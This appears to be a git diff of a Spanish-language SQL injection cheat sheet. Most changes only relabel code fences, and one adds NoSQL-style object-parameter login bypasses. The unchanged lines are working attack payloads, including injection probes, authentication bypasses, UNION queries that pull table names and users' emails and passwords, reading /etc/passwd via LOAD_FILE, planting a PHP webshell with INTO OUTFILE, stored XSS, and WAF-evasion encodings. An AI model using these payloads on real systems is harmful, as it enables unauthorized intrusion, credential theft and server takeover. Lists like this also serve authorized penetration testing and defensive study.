@@ -1,7 +1,7 @@
 # 🦕 ꧁𓊈SQL INJECTION𓊉꧂
 
 **`⃤⃞⃟⃤`** Mapa de inyeccion.
-```bash
+```rs
 Contexto     | Ejemplo usando una comilla
 --------------------------------------------
 Query string | ?id=1'...
@@ -19,7 +19,7 @@ Header       | X-Forwarded-For: 1'...
 ```
 
 **`⃤⃞⃟⃤`** Sondas.
-```bash
+```rs
 # Testing rapido. El 1 representa el numero o letra despues del parametro.
 ' " ) # || + >
 1||!{f'id'}union -- a%0Aselect@1,2,3 --
@@ -66,7 +66,7 @@ SELECT SLEEP(25)--
 ' AND JSON_CONTAINS(JSON_OBJECT('a',1),JSON_OBJECT('a',1)) AND '1'='1-- -
 ```
 **`⃤⃞⃟⃤`** Auth bypass.
-```bash
+```rs
 # Cambiar el "#" por "--" o "-- -" si es necesario.
 admin' OR JSON_LENGTH(JSON_OBJECT('a',1))=1%23
 admin' OR JSON_CONTAINS(JSON_OBJECT('u','admin'),JSON_OBJECT('u','admin'))%23
@@ -102,9 +102,13 @@ admin'%23
 %2527%2520OR%25201%253D1--%2520-
 '%09OR%091=1--%20-
 '%0AOR%0A1=1--%20-
+username=admin&password[password]=1
+username[username]=1&password[password]=1
+data = {"username": "admin", "password": {"password": 1}}
+{"username": {"username": 1}, "password": {"password": 1}}
 ```
 **`⃤⃞⃟⃤`** Cuando el servidor corta la comunicación.
-```bash
+```rs
 # "The connection was reset"
 .1union-- a%0Aselect 1,2,3
 1-.1union- a%0Aselect- 1,2,3
@@ -113,7 +117,7 @@ admin'%23
 1 *9e0union-- -a%0Aselect 1,2,3
 ```
 **`⃤⃞⃟⃤`** Version.
-```bash
+```rs
 # Payloads para detectar la version.
 1' UNION SELECT @@version,USER(),DATABASE()%23 <<< para 3 columnas
 1' AND @@version LIKE '%MariaDB'%23
@@ -121,19 +125,19 @@ admin'%23
 1' AND JSON_UNQUOTE(JSON_EXTRACT(JSON_OBJECT('v',@@version),'$.v')) LIKE '8.%'-- - <<< cambiar el numero
 ```
 **`⃤⃞⃟⃤`** Usuario y privilegios.
-```bash
+```rs
 # Payloads para ver privilegios. 3 columnas.
 1' UNION SELECT USER(),CURRENT_USER(),@@hostname%23
 1' UNION SELECT @@secure_file_priv,@@plugin_dir,@@datadir%23
 1' UNION SELECT @@character_set_connection,@@sql_mode,@@have_symlink%23
 ```
 **`⃤⃞⃟⃤`** Info sin UNION.
-```bash
+```rs
 1' AND DATABASE() LIKE '%'%23
 1' AND USER() LIKE '%@%'%23
 ```
 **`⃤⃞⃟⃤`** Deteccion de columnas con ORDER, UNION, GROUP y HAVING.
-```bash
+```rs
 # Cambiar el numero hasta la deteccion o NULL.
 1' ORDER BY 5%23 
 1' ORDER BY 5 --
@@ -146,14 +150,14 @@ admin'%23
 -1' HAVING 3 -- 
 ```
 **`⃤⃞⃟⃤`** Deteccion de columna reflejada.
-```bash
+```rs
 # Ejemplo para 3 columnas
 -1' UNION SELECT 'test1','test2','test3'%23
 -1' UNION SELECT 'test1','test2','test3'-- -
 -1' UNION SELECT 'test1','test2','test3'--
 ```
 **`⃤⃞⃟⃤`** Sintaxis de extraccion.
-```bash
+```rs
 # Tablas y columnas en una peticion separadas por '|'.
 ' union select 1, CONCAT(table_name, '|', column_name), 1 from information_schema.columns where table_schema = database() --
  
@@ -200,18 +204,18 @@ admin'%23
 
 ```
 **`⃤⃞⃟⃤`** Lectura de archivos (3 columnas).
-```bash
+```rs
 -1' UNION SELECT LOAD_FILE('/etc/passwd'),2,3%23
 -1' UNION SELECT LOAD_FILE('/var/www/html/index.php'),2,3%23
 ```
 **`⃤⃞⃟⃤`** Permisos de escritura (webshell y xss).
-```bash
+```rs
 # La webshell depende de la ruta y las columnas en este caso 3.
 1' UNION SELECT '<?php system($_GET[0]);?>',2,3 INTO OUTFILE '/var/www/html/shell.php'%23 
 1'; UPDATE [TABLA] SET [COLUMNA]='<script>alert(1)</script>' WHERE id=5%23
 ```
 **`⃤⃞⃟⃤`** WAF payloads (order by 10, group by 10 y union).
-```bash
+```rs
 # Mysql.
 1%09/*!ORDER*/%09/*!BY*/%0910%23
 1%0AorDER%0Aby%0A10%23
@@ -249,7 +253,7 @@ admin'%23
 -1' /**/union%09 /**/select%09 'A','B','C','D','E','F','G','H','J','K' -- -
 ```
 **`⃤⃞⃟⃤`** WAF payloads (Union select 3 columnas).
-```bash
+```rs
 # Tablas
 -1%09/*!UNION*/%09ALL%09/*!SELECT*/%09/*!NULL*/,(/*!SELECT*/%09GROUP_CONCAT(table_name)%09/*!FROM*/%09information_schema.tables%09/*!WHERE*/%09table_schema=DATABASE()),/*!NULL*/%23
 
@@ -280,7 +284,7 @@ admin'%23
 -1'%09/*!UNION*/%09/*!SELECT*/%091,2,group_concat(concat(email,0x3a,pass))%09from%09users%23
 ```
 **`⃤⃞⃟⃤`** Waf comments, whitespace y url encode.
-```bash
+```rs
 # Cometarios.
 /*!*/
 /**/
@@ -312,7 +316,7 @@ $ = %24
 * = %2A
 ```
 **`⃤⃞⃟⃤`** Payloads en nombre de imagen.
-```bash
+```rs
 imagen.jpg' AND (SELECT 1 FROM (SELECT(SLEEP(10)))x) -- -.jpg
 imagen.png' AND 1=2-- -.png
 imagen.jpg' AND EXTRACTVALUE(1,CONCAT(0x7e,VERSION())) -- -.jpg
